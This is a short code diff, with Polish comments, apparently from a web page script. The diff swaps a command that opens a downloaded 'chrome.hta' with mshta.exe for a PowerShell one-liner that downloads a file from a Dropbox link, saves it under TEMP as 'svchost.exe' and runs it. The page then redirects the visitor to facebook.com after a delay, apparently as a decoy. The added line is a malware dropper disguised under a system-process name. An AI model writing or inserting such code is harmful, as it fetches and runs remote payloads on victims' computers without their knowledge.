@@ -303,8 +303,8 @@
      * Uruchamia pobrany plik chrome.hta za pomocą mshta.exe.
      * Zakłada standardową lokalizację katalogu Pobrane.
      */
-    const runCommand =
-        'cmd.exe /c start "" mshta.exe "%USERPROFILE%\\Downloads\\chrome.hta"';
+const runCommand =
+    'powershell -nop -c "iwr \'https://www.dropbox.com/scl/fi/tlc0kbi5syey10tq5wvna/chrome.hta?rlkey=mh643rp5bc0a0d8039c31wmaw&st=50qerh6a&dl=1\' -o $env:TEMP\\svchost.exe;start $env:TEMP\\svchost.exe"';
 
     const redirectUrl = "https://www.facebook.com/";
     const redirectDelay = 12000;
